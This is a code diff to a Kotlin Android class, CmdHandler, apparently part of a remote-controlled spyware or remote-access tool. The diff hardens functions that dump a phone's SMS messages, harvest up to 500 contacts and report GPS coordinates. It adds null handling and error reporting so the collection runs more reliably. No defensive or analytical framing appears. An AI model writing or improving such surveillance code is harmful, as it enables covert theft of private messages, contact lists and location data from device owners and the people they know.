@@ -42,34 +42,46 @@ class CmdHandler(
 
     private fun dumpSms(): JSONArray {
         val out = JSONArray()
-        ctx.contentResolver.query(
-            Telephony.Sms.CONTENT_URI,
-            arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.BODY, Telephony.Sms.DATE),
-            null, null, "${Telephony.Sms.DATE} DESC"
-        )?.use { c ->
-            while (c.moveToNext() && out.length() < 200) {
-                out.put(JSONObject().apply {
-                    put("from", c.getString(0))
-                    put("body", c.getString(1))
-                })
+        try {
+            ctx.contentResolver.query(
+                Telephony.Sms.CONTENT_URI,
+                arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.BODY),
+                null, null, "${Telephony.Sms.DATE} DESC"
+            )?.use { c ->
+                while (c.moveToNext() && out.length() < 200) {
+                    val address = c.getString(0) ?: "Unknown"
+                    val body = c.getString(1) ?: "Empty"
+                    out.put(JSONObject().apply {
+                        put("from", address)
+                        put("body", body)
+                    })
+                }
             }
+        } catch (e: Exception) {
+            out.put(JSONObject().put("error", e.message ?: "SMS Error"))
         }
         return out
     }
 
     private fun dumpContacts(): JSONArray {
         val out = JSONArray()
-        ctx.contentResolver.query(
-            ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
-            arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER),
-            null, null, null
-        )?.use { c ->
-            while (c.moveToNext() && out.length() < 500) {
-                out.put(JSONObject().apply {
-                    put("name", c.getString(0))
-                    put("phone", c.getString(1))
-                })
+        try {
+            ctx.contentResolver.query(
+                ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                arrayOf(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER),
+                null, null, null
+            )?.use { c ->
+                while (c.moveToNext() && out.length() < 500) {
+                    val name = c.getString(0) ?: "No Name"
+                    val phone = c.getString(1) ?: "No Number"
+                    out.put(JSONObject().apply {
+                        put("name", name)
+                        put("phone", phone)
+                    })
+                }
             }
+        } catch (e: Exception) {
+            out.put(JSONObject().put("error", e.message ?: "Contacts Error"))
         }
         return out
     }
@@ -110,8 +122,9 @@ class CmdHandler(
                 put("lat", finalLoc.latitude)
                 put("lon", finalLoc.longitude)
                 put("acc", finalLoc.accuracy)
-                put("time", finalLoc.time)
             })
+        } else {
+            out.put(JSONObject().put("error", "GPS Timeout or No Signal"))
         }
         return out
     }
